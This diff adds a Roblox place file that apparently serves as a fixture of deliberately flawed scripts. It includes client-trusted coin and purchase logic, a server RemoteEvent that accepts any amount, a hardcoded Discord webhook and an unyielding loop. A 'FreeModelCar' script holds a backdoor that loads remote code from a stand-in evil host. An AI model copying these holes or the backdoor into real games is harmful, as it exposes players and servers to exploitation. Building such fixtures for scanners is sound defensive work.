@@ -1,0 +1,123 @@
+<roblox xmlns:xmime="http://www.w3.org/2005/05/xmlmime" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:noNamespaceSchemaLocation="http://www.roblox.com/roblox.xsd" version="4">
+	<Meta name="ExplicitAutoJoints">true</Meta>
+	<Item class="ReplicatedStorage" referent="RBX00000004">
+		<Properties>
+			<string name="Name">ReplicatedStorage</string>
+		</Properties>
+		<Item class="Folder" referent="RBX00000003">
+			<Properties>
+				<string name="Name">Remotes</string>
+			</Properties>
+			<Item class="RemoteEvent" referent="RBX00000001">
+				<Properties>
+					<string name="Name">AddCoins</string>
+				</Properties>
+			</Item>
+			<Item class="RemoteEvent" referent="RBX00000002">
+				<Properties>
+					<string name="Name">Buy</string>
+				</Properties>
+			</Item>
+		</Item>
+	</Item>
+	<Item class="StarterGui" referent="RBX00000007">
+		<Properties>
+			<string name="Name">StarterGui</string>
+		</Properties>
+		<Item class="Folder" referent="RBX00000006">
+			<Properties>
+				<string name="Name">ShopGui</string>
+			</Properties>
+			<Item class="LocalScript" referent="RBX00000005">
+				<Properties>
+					<string name="Name">BuyCoins</string>
+					<bool name="Disabled">false</bool>
+					<ProtectedString name="Source"><![CDATA[local MarketplaceService = game:GetService("MarketplaceService")
+local player = game.Players.LocalPlayer
+script.Parent.MouseButton1Click:Connect(function()
+	MarketplaceService:PromptProductPurchase(player, 1180042)
+end)
+-- Ownership check only on the client
+if MarketplaceService:UserOwnsGamePassAsync(player.UserId, 99887766) then
+	player.Character.Humanoid.WalkSpeed = 32
+end
+player.leaderstats.Coins.Value = player.leaderstats.Coins.Value + 10
+]]></ProtectedString>
+				</Properties>
+			</Item>
+		</Item>
+	</Item>
+	<Item class="ServerScriptService" referent="RBX0000000C">
+		<Properties>
+			<string name="Name">ServerScriptService</string>
+		</Properties>
+		<Item class="Script" referent="RBX00000008">
+			<Properties>
+				<string name="Name">Shop</string>
+				<bool name="Disabled">false</bool>
+				<ProtectedString name="Source"><![CDATA[local ReplicatedStorage = game:GetService("ReplicatedStorage")
+ReplicatedStorage.Remotes.AddCoins.OnServerEvent:Connect(function(player, amount)
+	player.leaderstats.Coins.Value += amount
+end)
+]]></ProtectedString>
+			</Properties>
+		</Item>
+		<Item class="Script" referent="RBX00000009">
+			<Properties>
+				<string name="Name">Data</string>
+				<bool name="Disabled">false</bool>
+				<ProtectedString name="Source"><![CDATA[local DataStoreService = game:GetService("DataStoreService")
+local store = DataStoreService:GetDataStore("Coins")
+game.Players.PlayerAdded:Connect(function(player)
+	local coins = store:GetAsync(player.UserId) or 0
+	wait(1)
+end)
+game.Players.PlayerRemoving:Connect(function(player)
+	store:SetAsync(player.UserId, player.leaderstats.Coins.Value)
+end)
+]]></ProtectedString>
+			</Properties>
+		</Item>
+		<Item class="Script" referent="RBX0000000A">
+			<Properties>
+				<string name="Name">Logger</string>
+				<bool name="Disabled">false</bool>
+				<ProtectedString name="Source"><![CDATA[local HttpService = game:GetService("HttpService")
+local WEBHOOK = "https://discord.com/api/webhooks/123456789012345678/abcdefghijklmnopqrstuvwxyzABCDEFGHIJ_0123456789"
+HttpService:PostAsync(WEBHOOK, HttpService:JSONEncode({ content = "joined" }))
+]]></ProtectedString>
+			</Properties>
+		</Item>
+		<Item class="Script" referent="RBX0000000B">
+			<Properties>
+				<string name="Name">Spinner</string>
+				<bool name="Disabled">false</bool>
+				<ProtectedString name="Source"><![CDATA[local part = workspace.Spinner
+while true do
+	part.CFrame = part.CFrame * CFrame.Angles(0, 0.01, 0)
+end
+]]></ProtectedString>
+			</Properties>
+		</Item>
+	</Item>
+	<Item class="Workspace" referent="RBX0000000F">
+		<Properties>
+			<string name="Name">Workspace</string>
+		</Properties>
+		<Item class="Folder" referent="RBX0000000E">
+			<Properties>
+				<string name="Name">FreeModelCar</string>
+			</Properties>
+			<Item class="Script" referent="RBX0000000D">
+				<Properties>
+					<string name="Name">Handler</string>
+					<bool name="Disabled">false</bool>
+					<ProtectedString name="Source"><![CDATA[require(4410286651)
+local f = loadstring(game:GetService("HttpService"):GetAsync("https://evil.example.com/payload.lua"))
+getfenv()["print"]("hi")
+]]></ProtectedString>
+				</Properties>
+			</Item>
+		</Item>
+	</Item>
+</roblox>
